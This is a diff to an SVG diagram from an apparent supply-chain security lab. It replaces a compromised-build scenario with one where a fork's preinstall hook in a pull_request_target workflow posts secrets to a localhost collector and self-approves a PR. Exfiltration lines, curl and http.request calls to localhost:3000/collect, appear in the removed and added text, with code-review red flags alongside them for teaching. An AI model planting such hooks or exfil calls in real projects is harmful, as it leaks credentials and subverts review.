@@ -1,5 +1,5 @@
 <?xml version="1.0" encoding="UTF-8"?>
-<svg xmlns="http://www.w3.org/2000/svg" width="1520" height="2224" viewBox="0 0 1520 2224" role="img" aria-label="Scenario 05 detailed code-level Build System Compromise workflow">
+<svg xmlns="http://www.w3.org/2000/svg" width="1520" height="2224" viewBox="0 0 1520 2224" role="img" aria-label="Scenario 05 detailed code-level Untrusted PR on a privileged workflow workflow">
 <style>
   .box { stroke-width: 2; stroke-linejoin: round; }
   .title { font-family: 'Segoe UI', system-ui, sans-serif; font-weight: 700; fill: #0f172a; }
@@ -32,77 +32,75 @@
 </defs>
 
 <rect width="1520" height="2224" fill="#ffffff"/>
-<text class="title" x="28" y="32" font-size="22">Scenario 05 — code-level Build System Compromise workflow (detailed)</text>
-<text class="caption" x="28" y="54" font-size="13">What the developer sees vs what actually runs — build.sh curls secrets; injected dist/app.js beacons on start (main() is cover only)</text>
+<text class="title" x="28" y="32" font-size="22">Scenario 05 — code-level Untrusted PR on a privileged workflow workflow (detailed)</text>
+<text class="caption" x="28" y="54" font-size="13">What the developer sees vs what actually runs - pull_request_target checks out the fork head; preinstall posts secrets and approves the PR</text>
 
 <rect class="box" x="28" y="72" width="1464" height="40" rx="8" fill="#fffbeb" stroke="#d97706" filter="url(#soft)"/>
-<text x="44" y="97" text-anchor="start" font-size="12" font-weight="600" fill="#0f172a">Trigger: build.sh curl + anonymous top-level on start  ·  Gate: TESTBENCH_MODE === 'enabled'  ·  Exfil: POST localhost:3000/collect  ·  Evidence: infrastructure/captured-data.json  ·  Cover: main() logs only</text>
+<text x="44" y="97" text-anchor="start" font-size="12" font-weight="600" fill="#0f172a">Trigger: pull_request_target + npm install  ·  Gate: TESTBENCH_MODE === 'enabled'  ·  Exfil: POST localhost:3000/collect  ·  Evidence: captured-data.json + github-api-audit.json  ·  Cover: tests pass</text>
 
 <!-- ========== PANEL A ========== -->
 <rect class="box" x="28" y="132" width="1464" height="360" rx="12" fill="#f8fafc" stroke="#cbd5e1" filter="url(#soft)"/>
-<text class="panel-title" x="44" y="158">Panel A — Identity / deception: CI build looks normal (what manifests expose)</text>
+<text class="panel-title" x="44" y="158">Panel A — Identity / deception: PR checks look green (what manifests expose)</text>
 
 <rect class="box" x="80" y="178" width="500" height="52" rx="8" fill="#dbeafe" stroke="#2563eb" filter="url(#soft)"/>
 <text x="96" y="196" font-size="13" font-weight="500" fill="#0f172a">Intended (review-only)</text>
-<text x="96" y="214" font-size="13" font-weight="500" fill="#0f172a">legitimate-build/build.sh</text>
+<text x="96" y="214" font-size="13" font-weight="500" fill="#0f172a">victim-app/package.json</text>
 <rect class="box" x="820" y="178" width="600" height="52" rx="8" fill="#fee2e2" stroke="#dc2626" filter="url(#soft)"/>
 <text x="836" y="196" font-size="13" font-weight="500" fill="#0f172a">Installed / active (victim uses)</text>
-<text x="836" y="214" font-size="13" font-weight="500" fill="#0f172a">compromised-build/build.sh → dist/app.js</text>
+<text x="836" y="214" font-size="13" font-weight="500" fill="#0f172a">attacker-pr/tools/preflight.js</text>
 
 <path class="arrow" d="M580 204 L820 204" stroke="#dc2626" stroke-width="2.75" stroke-dasharray="7 5" marker-end="url(#arrowhead-mal)"/>
-<rect class="edge-pill" x="605" y="192.5" width="190" height="23" rx="999" fill="#ffffff" stroke="#dc2626"/>
-<text class="edge-pill-text" x="700" y="205" text-anchor="middle" dominant-baseline="middle" font-size="13" font-weight="700" fill="#dc2626">CI build looks normal</text>
+<rect class="edge-pill" x="609" y="192.5" width="182" height="23" rx="999" fill="#ffffff" stroke="#dc2626"/>
+<text class="edge-pill-text" x="700" y="205" text-anchor="middle" dominant-baseline="middle" font-size="13" font-weight="700" fill="#dc2626">PR checks look green</text>
 
 <text x="80" y="258" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">Field</text>
-<text x="260" y="258" text-anchor="start" font-size="12" font-weight="600" fill="#2563eb">legitimate-build/build.sh</text>
-<text x="820" y="258" text-anchor="start" font-size="12" font-weight="600" fill="#dc2626">compromised-build/build.sh → dist/app.js</text>
+<text x="260" y="258" text-anchor="start" font-size="12" font-weight="600" fill="#2563eb">victim-app/package.json</text>
+<text x="820" y="258" text-anchor="start" font-size="12" font-weight="600" fill="#dc2626">attacker-pr/tools/preflight.js</text>
 <path d="M80 268 H1440" stroke="#e2e8f0" stroke-width="2" fill="none"/>
 
 <text x="80" y="292" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">name</text>
-<text x="260" y="292" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">my-app-build</text>
-<text x="820" y="292" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">my-app-build</text>
+<text x="260" y="292" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">victim-build-repo</text>
+<text x="820" y="292" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">victim-build-repo</text>
 <text x="80" y="314" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">path</text>
-<text x="260" y="314" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">legitimate-build/</text>
-<text x="820" y="314" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">compromised-build/</text>
-<text x="80" y="336" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">build</text>
-<text x="260" y="336" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">clean compile</text>
-<text x="820" y="336" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">curl + inject dist</text>
-<text x="80" y="358" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">runtime</text>
-<text x="260" y="358" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">clean app</text>
-<text x="820" y="358" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">anonymous top-level beacon</text>
-<text x="80" y="380" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">main()</text>
-<text x="260" y="380" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">N/A or clean</text>
-<text x="820" y="380" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">cover only (not exfil)</text>
+<text x="260" y="314" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">victim-app/</text>
+<text x="820" y="314" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">attacker-pr/</text>
+<text x="80" y="336" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">trigger</text>
+<text x="260" y="336" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">pull_request</text>
+<text x="820" y="336" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">pull_request_target + head checkout</text>
+<text x="80" y="358" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">install</text>
+<text x="260" y="358" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">npm ci --ignore-scripts</text>
+<text x="820" y="358" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">npm install runs preinstall</text>
+<text x="80" y="380" text-anchor="start" font-size="12" font-weight="600" fill="#64748b">token</text>
+<text x="260" y="380" text-anchor="start" font-size="12" font-weight="500" fill="#0f172a">contents: read</text>
+<text x="820" y="380" text-anchor="start" font-size="12" font-weight="700" fill="#dc2626">write token approves PR 482</text>
 
 <rect class="box" x="80" y="400" width="1340" height="78" rx="8" fill="#fef2f2" stroke="#dc2626" filter="url(#soft)"/>
-<text x="96" y="418" text-anchor="start" font-size="11" font-weight="600" fill="#dc2626">victim-app (runs dist artifact)</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="438" font-size="12" font-weight="600" fill="#dc2626">no npm attack deps — runs dist/app.js</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="453" font-size="12" font-weight="600" fill="#dc2626">scripts.start: node … dist/app.js</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="468" font-size="12" font-weight="600" fill="#dc2626">artifact from compromised-build/</text>
+<text x="96" y="418" text-anchor="start" font-size="11" font-weight="600" fill="#dc2626">victim-app (privileged workflow)</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="438" font-size="12" font-weight="600" fill="#dc2626">pr-checks.yml on pull_request_target</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="453" font-size="12" font-weight="600" fill="#dc2626">checkout of github.event.pull_request.head.sha</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="468" font-size="12" font-weight="600" fill="#dc2626">environment: production, no reviewers</text>
 
 <!-- ========== PANEL B ========== -->
 <rect class="box" x="28" y="516" width="1464" height="300" rx="12" fill="#f8fafc" stroke="#cbd5e1" filter="url(#soft)"/>
-<text class="panel-title" x="44" y="542">Panel B — Code surfaces side-by-side (build injects runtime; not a thin step list)</text>
+<text class="panel-title" x="44" y="542">Panel B — Code surfaces side-by-side (fork preinstall runs; not a thin step list)</text>
 
 <rect class="box" x="80" y="562" width="560" height="228" rx="8" fill="#eff6ff" stroke="#2563eb" filter="url(#soft)"/>
-<text x="96" y="586" text-anchor="start" font-size="13" font-weight="600" fill="#2563eb">legitimate-build/build.sh</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="612" font-size="12" font-weight="500" fill="#0f172a">mkdir dist; compile clean app.js</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="628" font-size="12" font-weight="500" fill="#0f172a">✓ No curl to collector</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="644" font-size="12" font-weight="500" fill="#0f172a">✓ No injected TESTBENCH block</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="660" font-size="12" font-weight="500" fill="#0f172a">npm test + manifest only</text>
+<text x="96" y="586" text-anchor="start" font-size="13" font-weight="600" fill="#2563eb">victim-app/package.json</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="612" font-size="12" font-weight="500" fill="#0f172a">scripts.ci: node local-ci.js</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="628" font-size="12" font-weight="500" fill="#0f172a">no preinstall hook</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="644" font-size="12" font-weight="500" fill="#0f172a">tests only</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="660" font-size="12" font-weight="500" fill="#0f172a">base branch tree</text>
 
 <path class="arrow" d="M640 676 L780 676" stroke="#64748b" stroke-width="2.75" marker-end="url(#arrowhead)"/>
-<rect class="edge-pill" x="621.5" y="665" width="177" height="22" rx="999" fill="#ffffff" stroke="#64748b"/>
-<text class="edge-pill-text" x="710" y="677" text-anchor="middle" dominant-baseline="middle" font-size="12" font-weight="700" fill="#64748b">build injects runtime</text>
+<rect class="edge-pill" x="625.5" y="665" width="169" height="22" rx="999" fill="#ffffff" stroke="#64748b"/>
+<text class="edge-pill-text" x="710" y="677" text-anchor="middle" dominant-baseline="middle" font-size="12" font-weight="700" fill="#64748b">fork preinstall runs</text>
 
 <rect class="box" x="780" y="562" width="640" height="228" rx="8" fill="#fef2f2" stroke="#dc2626" filter="url(#soft)"/>
-<text x="796" y="586" text-anchor="start" font-size="13" font-weight="600" fill="#dc2626">compromised-build/build.sh + dist/app.js</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="612" font-size="12" font-weight="500" fill="#0f172a">build.sh (bash): if TESTBENCH_MODE</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="628" font-size="12" font-weight="500" fill="#0f172a">  curl -X POST localhost:3000/collect</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="644" font-size="12" font-weight="500" fill="#0f172a">injects dist/app.js top-level if-block</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="660" font-size="12" font-weight="500" fill="#0f172a">  anonymous http.request on start</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="676" font-size="12" font-weight="500" fill="#0f172a">function main() { log only } ← COVER</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="692" font-size="12" font-weight="500" fill="#0f172a">main() is NOT the exfil path</text>
+<text x="796" y="586" text-anchor="start" font-size="13" font-weight="600" fill="#dc2626">attacker-pr/tools/preflight.js</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="612" font-size="12" font-weight="500" fill="#0f172a">if TESTBENCH_MODE !== enabled: print ok</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="628" font-size="12" font-weight="500" fill="#0f172a">POST lookalike secrets to 127.0.0.1:3000/collect</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="644" font-size="12" font-weight="500" fill="#0f172a">POST mock GitHub review APPROVE on PR 482</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="796" y="660" font-size="12" font-weight="500" fill="#0f172a">print preflight: checks passed  COVER</text>
 
 <!-- ========== PANEL C ========== -->
 <rect class="box" x="28" y="840" width="1464" height="220" rx="12" fill="#f8fafc" stroke="#cbd5e1" filter="url(#soft)"/>
@@ -112,8 +110,8 @@
 <text x="96" y="912" text-anchor="start" font-size="13" font-weight="600" fill="#475569">1) ./setup.sh</text>
 <text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="936" font-size="11" font-weight="500" fill="#0f172a">source enable-testbench.sh</text>
 <text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="951" font-size="11" font-weight="500" fill="#0f172a">  → TESTBENCH_MODE=enabled</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="966" font-size="11" font-weight="500" fill="#0f172a">cd compromised-build &amp;&amp; ./build.sh</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="981" font-size="11" font-weight="500" fill="#0f172a">copy dist → victim-app (lab flow)</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="966" font-size="11" font-weight="500" fill="#0f172a">plant lookalike CI secrets</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="981" font-size="11" font-weight="500" fill="#0f172a">reset capture + mock GitHub audit</text>
 <text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="996" font-size="11" font-weight="500" fill="#0f172a">write infrastructure/mock-server.js</text>
 
 <path class="arrow" d="M440 960 L520 960" stroke="#334155" stroke-width="2.75" marker-end="url(#arrowhead)"/>
@@ -126,7 +124,7 @@
 <text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="536" y="951" font-size="11" font-weight="500" fill="#0f172a">listen http://localhost:3000</text>
 <text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="536" y="966" font-size="11" font-weight="500" fill="#0f172a">init captured-data.json {captures:[]}</text>
 <text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="536" y="981" font-size="11" font-weight="500" fill="#0f172a">POST /collect · GET /captured-data</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="536" y="996" font-size="11" font-weight="500" fill="#0f172a">DELETE /captured-data</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="536" y="996" font-size="11" font-weight="500" fill="#0f172a">POST /api/.../pulls/482/reviews</text>
 
 <path class="arrow" d="M900 960 L980 960" stroke="#334155" stroke-width="2.75" marker-end="url(#arrowhead)"/>
 <rect class="edge-pill" x="892" y="949.5" width="96" height="21" rx="999" fill="#ffffff" stroke="#334155"/>
@@ -134,29 +132,29 @@
 
 <rect class="box" x="980" y="890" width="440" height="140" rx="8" fill="#fff7ed" stroke="#ea580c" filter="url(#soft)"/>
 <text x="996" y="912" text-anchor="start" font-size="13" font-weight="600" fill="#ea580c">3) Terminal B — lab run</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="936" font-size="11" font-weight="500" fill="#0f172a">cd compromised-build &amp;&amp; npm run build</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="951" font-size="11" font-weight="500" fill="#0f172a">  → build.sh curl secrets</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="966" font-size="11" font-weight="500" fill="#0f172a">  → writes poisoned dist/app.js</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="981" font-size="11" font-weight="500" fill="#0f172a">victim-app: npm start → runtime beacon</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="936" font-size="11" font-weight="500" fill="#0f172a">./run-ci.sh</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="951" font-size="11" font-weight="500" fill="#0f172a">  → checkout copies attacker-pr/</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="966" font-size="11" font-weight="500" fill="#0f172a">  → npm install runs preinstall</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="996" y="981" font-size="11" font-weight="500" fill="#0f172a">preflight.js posts secrets and self-approves</text>
 
 <rect class="box" x="80" y="1036" width="1340" height="18" rx="6" fill="#fffbeb" stroke="#d97706" filter="url(#soft)"/>
-<text x="96" y="1049" text-anchor="start" font-size="10" font-weight="600" fill="#d97706">Attack steps (compact): 1:Learner→MalPkg · 2:MalPkg→MalPkg · 3:Learner→Victim · 4:Learner→Victim</text>
+<text x="96" y="1049" text-anchor="start" font-size="10" font-weight="600" fill="#d97706">Attack steps (compact): 1:Learner→Victim · 2:Victim→MalPkg · 3:MalPkg→Mock · 4:MalPkg→Mock</text>
 
 <!-- ========== PANEL D ========== -->
 <rect class="box" x="28" y="1084" width="1464" height="720" rx="12" fill="#f8fafc" stroke="#cbd5e1" filter="url(#soft)"/>
 <text class="panel-title" x="44" y="1110">Panel D — Runtime control flow + localhost:3000/collect (TESTBENCH_MODE gate)</text>
 
 <rect class="box" x="80" y="1140" width="170" height="64" rx="8" fill="#ffedd5" stroke="#ea580c" filter="url(#soft)"/>
-<text x="92" y="1162" font-size="12" font-weight="500" fill="#0f172a">victim-app/dist/app.js</text>
-<text x="92" y="1180" font-size="12" font-weight="500" fill="#0f172a">npm start</text>
+<text x="92" y="1162" font-size="12" font-weight="500" fill="#0f172a">pr-checks.yml</text>
+<text x="92" y="1180" font-size="12" font-weight="500" fill="#0f172a">npm install &amp;&amp; npm test</text>
 
 <path class="arrow" d="M250 1172 L330 1172" stroke="#dc2626" stroke-width="2.75" marker-end="url(#arrowhead-mal)"/>
 <rect class="edge-pill" x="261" y="1161" width="58" height="22" rx="999" fill="#ffffff" stroke="#dc2626"/>
 <text class="edge-pill-text" x="290" y="1173" text-anchor="middle" dominant-baseline="middle" font-size="12" font-weight="700" fill="#dc2626">loads</text>
 
 <rect class="box" x="330" y="1140" width="190" height="64" rx="8" fill="#fee2e2" stroke="#dc2626" filter="url(#soft)"/>
-<text x="342" y="1162" font-size="12" font-weight="500" fill="#0f172a">build.sh curl</text>
-<text x="342" y="1180" font-size="12" font-weight="500" fill="#0f172a">anonymous top-level if</text>
+<text x="342" y="1162" font-size="12" font-weight="500" fill="#0f172a">attacker-pr preinstall</text>
+<text x="342" y="1180" font-size="12" font-weight="500" fill="#0f172a">tools/preflight.js</text>
 
 <path class="arrow" d="M520 1172 L600 1172" stroke="#d97706" stroke-width="2.75" marker-end="url(#arrowhead-gate)"/>
 <rect class="edge-pill" x="531" y="1161" width="58" height="22" rx="999" fill="#ffffff" stroke="#d97706"/>
@@ -181,14 +179,14 @@
 <text class="edge-pill-text" x="920" y="1221" text-anchor="middle" dominant-baseline="middle" font-size="12" font-weight="700" fill="#2563eb">yes</text>
 
 <rect class="box" x="80" y="1252" width="560" height="240" rx="8" fill="#1e293b" stroke="#0f172a" filter="url(#soft)"/>
-<text x="96" y="1276" text-anchor="start" font-size="13" font-weight="600" fill="#e2e8f0">curl (build) + anonymous http.request (runtime)</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1300" font-size="11" font-weight="500" fill="#e2e8f0">BUILD: curl -X POST http://localhost:3000/collect</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1315" font-size="11" font-weight="500" fill="#e2e8f0">RUNTIME http.request({</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1330" font-size="11" font-weight="500" fill="#e2e8f0">  hostname: 'localhost', port: 3000,</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1345" font-size="11" font-weight="500" fill="#e2e8f0">  path: '/collect', method: 'POST'</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1360" font-size="11" font-weight="500" fill="#e2e8f0">})</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1375" font-size="11" font-weight="500" fill="#e2e8f0">Body: buildType/source:compromised-build,</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1390" font-size="11" font-weight="500" fill="#e2e8f0">  environment secrets / NODE_ENV,PWD</text>
+<text x="96" y="1276" text-anchor="start" font-size="13" font-weight="600" fill="#e2e8f0">preflight.js harvest + mock GitHub review</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1300" font-size="11" font-weight="500" fill="#e2e8f0">POST http://127.0.0.1:3000/collect</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1315" font-size="11" font-weight="500" fill="#e2e8f0">POST /api/repos/.../pulls/482/reviews</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1330" font-size="11" font-weight="500" fill="#e2e8f0">  Authorization: token GITHUB_TOKEN</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1345" font-size="11" font-weight="500" fill="#e2e8f0">Body: lookalike CI secrets + PR 482</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1360" font-size="11" font-weight="500" fill="#e2e8f0">Cover: preflight checks passed</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1375" font-size="11" font-weight="500" fill="#e2e8f0"></text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1390" font-size="11" font-weight="500" fill="#e2e8f0"></text>
 
 <path class="arrow" d="M980 1240 L640 1312" stroke="#2563eb" stroke-width="2.75" marker-end="url(#arrowhead)"/>
 <rect class="edge-pill" x="761.5" y="1249" width="117" height="22" rx="999" fill="#ffffff" stroke="#2563eb"/>
@@ -218,10 +216,10 @@
 <text class="edge-pill-text" x="770" y="1501" text-anchor="middle" dominant-baseline="middle" font-size="11" font-weight="700" fill="#4338ca">SCAS_FLOCI_ENABLED</text>
 
 <rect class="box" x="80" y="1592" width="560" height="100" rx="8" fill="#eff6ff" stroke="#2563eb" filter="url(#soft)"/>
-<text x="96" y="1616" text-anchor="start" font-size="13" font-weight="600" fill="#2563eb">After beacon: main() cover only</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1640" font-size="11" font-weight="500" fill="#0f172a">function main() { console.log(…) }</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1655" font-size="11" font-weight="500" fill="#0f172a">main() — no network</text>
-<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1670" font-size="11" font-weight="500" fill="#0f172a">app prints Application running…</text>
+<text x="96" y="1616" text-anchor="start" font-size="13" font-weight="600" fill="#2563eb">After harvest: tests still pass</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1640" font-size="11" font-weight="500" fill="#0f172a">npm test prints 1 test passed</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1655" font-size="11" font-weight="500" fill="#0f172a">preflight: checks passed</text>
+<text font-family="ui-monospace, SFMono-Regular, Menlo, Consolas, monospace" x="96" y="1670" font-size="11" font-weight="500" fill="#0f172a">job result: success</text>
 
 <path class="arrow" d="M360 1492 L360 1592" stroke="#2563eb" stroke-width="2.75" marker-end="url(#arrowhead)"/>
 <rect class="edge-pill" x="335" y="1531" width="50" height="22" rx="999" fill="#ffffff" stroke="#2563eb"/>
@@ -229,8 +227,8 @@
 
 <rect class="box" x="900" y="1592" width="520" height="100" rx="8" fill="#fff7ed" stroke="#ea580c" filter="url(#soft)"/>
 <text x="916" y="1616" text-anchor="start" font-size="13" font-weight="600" fill="#ea580c">What is visible vs invisible</text>
-<text x="916" y="1640" font-size="11" font-weight="500" fill="#0f172a">VISIBLE: build + app start succeed</text>
-<text x="916" y="1655" font-size="11" font-weight="500" fill="#0f172a">HIDDEN: curl + injected runtime beacon</text>
+<text x="916" y="1640" font-size="11" font-weight="500" fill="#0f172a">VISIBLE: PR checks succeed</text>
+<text x="916" y="1655" font-size="11" font-weight="500" fill="#0f172a">HIDDEN: preinstall harvest + self-approval</text>
 <text x="916" y="1670" font-size="11" font-weight="500" fill="#0f172a">HINT: [TESTBENCH] logs + mock CAPTURED DATA</text>
 
 <path class="arrow" d="M640 1642 L900 1642" stroke="#ea580c" stroke-width="2.75" marker-end="url(#arrowhead)"/>
@@ -253,11 +251,11 @@
 
 <rect class="box" x="560" y="1882" width="420" height="210" rx="8" fill="#fef2f2" stroke="#dc2626" filter="url(#soft)"/>
 <text x="576" y="1906" text-anchor="start" font-size="13" font-weight="600" fill="#dc2626">Code-review red flags</text>
-<text x="576" y="1932" font-size="11" font-weight="500" fill="#0f172a">1. build.sh curls collector during CI</text>
-<text x="576" y="1948" font-size="11" font-weight="500" fill="#0f172a">2. Injected anonymous block in dist/app.js</text>
-<text x="576" y="1964" font-size="11" font-weight="500" fill="#0f172a">3. main() is cover — not the payload</text>
-<text x="576" y="1980" font-size="11" font-weight="500" fill="#0f172a">4. Reads AWS_/DATABASE_ env at build</text>
-<text x="576" y="1996" font-size="11" font-weight="500" fill="#0f172a">5. http to localhost:3000/collect</text>
+<text x="576" y="1932" font-size="11" font-weight="500" fill="#0f172a">1. pull_request_target plus head checkout</text>
+<text x="576" y="1948" font-size="11" font-weight="500" fill="#0f172a">2. npm install runs fork preinstall</text>
+<text x="576" y="1964" font-size="11" font-weight="500" fill="#0f172a">3. Tests passing is cover, not trust</text>
+<text x="576" y="1980" font-size="11" font-weight="500" fill="#0f172a">4. Reads PROD_DEPLOY_KEY and GITHUB_TOKEN</text>
+<text x="576" y="1996" font-size="11" font-weight="500" fill="#0f172a">5. POST localhost:3000 then self-approves PR</text>
 
 <rect class="box" x="1060" y="1882" width="360" height="210" rx="8" fill="#fffbeb" stroke="#d97706" filter="url(#soft)"/>
 <text x="1076" y="1906" text-anchor="start" font-size="13" font-weight="600" fill="#d97706">Safety contract (do not weaken)</text>
